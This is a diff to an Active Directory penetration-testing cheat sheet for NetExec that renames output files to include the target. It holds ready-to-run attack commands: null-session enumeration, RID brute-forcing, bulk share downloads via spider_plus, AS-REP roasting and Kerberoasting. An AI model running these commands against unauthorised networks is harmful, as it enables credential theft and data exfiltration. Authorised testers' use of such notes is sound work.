@@ -42,7 +42,7 @@ Usually only `smb` or `winrm` are "true" admin, but the rest usually include som
 For simple hostname to IP address resolution
 
 ```bash
-nxc smb <DC_IP> --generate-hosts-file nxc_hosts && sudo cp -v /etc/hosts /etc/hosts.bak_$(date +%Y-%m-%d_%H:%M:%S) && cat nxc_hosts | sudo tee -a /etc/hosts
+nxc smb <DC_IP> --generate-hosts-file "nxc_hosts_<DC_IP>" && sudo cp -v /etc/hosts /etc/hosts.bak_$(date +%Y-%m-%d_%H:%M:%S) && cat "nxc_hosts_<DC_IP>" | sudo tee -a /etc/hosts
 ```
 
 ### Generate `krb5.conf` File
@@ -145,7 +145,7 @@ nxc smb <TARGET> -u '' -p '' --users --shares --pass-pol --rid-brute 10000
 nxc ldap <DC_FQDN> -u '' -p '' --groups --computers
 
 # Parse out users from RID brute
-grep SidTypeUser nxc_rid_users.txt | cut -d "\\" -f 2 | cut -d " " -f 1 | grep -v \\$ > nxc_users.txt
+grep SidTypeUser nxc_rid_users.txt | cut -d "\\" -f 2 | cut -d " " -f 1 | grep -v \\$ > "nxc_users_<TARGET>.txt"
 ```
 
 ### User Enumeration
@@ -252,7 +252,7 @@ netexec smb <TARGET> -u <USER> -p '<PASSWORD>' --spider <SHARE> --only-files
 Bulk download all files from all shares except the excluded defaults; max file size `2 MB`
 
 ```bash
-nxc smb <TARGET> -u <USER> -p <PASS> -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=$HOME/my_data/nxc_spider MAX_FILE_SIZE=$((2 * 1024 * 1024)) EXCLUDE_FILTER='admin$,c$,ipc$,print$'
+nxc smb <TARGET> -u <USER> -p <PASS> -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=$HOME/my_data/nxc_spider_<TARGET> MAX_FILE_SIZE=$((2 * 1024 * 1024)) EXCLUDE_FILTER='admin$,c$,ipc$,print$'
 ```
 
 ### `gpp_password` and `gpp_autologin`
@@ -466,10 +466,10 @@ See [best user wordlists for good defaults to try first.]({{% ref "Docs/5 - Expl
 ```bash
 # WITHOUT creds -- REQUIRES user list
 # NOTE: might be incomplete
-nxc ldap <DC_FQDN> -u <USERS_LIST> -p '' --asreproast nxc_asreproast_bruteforce.txt
+nxc ldap <DC_FQDN> -u <USERS_LIST> -p '' --asreproast "nxc_asreproast_bruteforce_<DC_FQDN>.txt"
 
 # WITH any valid domain user -- finds ALL ACCOUNTS
-nxc ldap <DC_FQDN> -u <USER> -p '<PASSWORD>' --asreproast nxc_asreproast_credentialed.txt
+nxc ldap <DC_FQDN> -u <USER> -p '<PASSWORD>' --asreproast "nxc_asreproast_credentialed_<DC_FQDN>.txt"
 ```
 
 ### KERBEROAST
@@ -480,10 +480,10 @@ Requests TGS tickets for accounts with SPNs set. The TGS is encrypted with the s
 
 ```bash
 # REQUIRES any valid domain user -- finds ALL SPN ACCOUNTS automatically
-nxc ldap <DC_FQDN> -u <USER> -p '<PASSWORD>' --kerberoasting nxc_kerberoast.txt
+nxc ldap <DC_FQDN> -u <USER> -p '<PASSWORD>' --kerberoasting "nxc_kerberoast_<DC_FQDN>.txt"
 
 # Targeted Kerberoast
-nxc ldap <DC_FQDN> -u <USER> -p '<PASSWORD>' --kerberoasting nxc_targeted_kerberoast.txt --kerberoast-account <TARGET_USER>
+nxc ldap <DC_FQDN> -u <USER> -p '<PASSWORD>' --kerberoasting "nxc_targeted_kerberoast_<DC_FQDN>_<TARGET_USER>.txt" --kerberoast-account <TARGET_USER>
 ```
 
 ### BloodHound-CE-Python via `netexec`
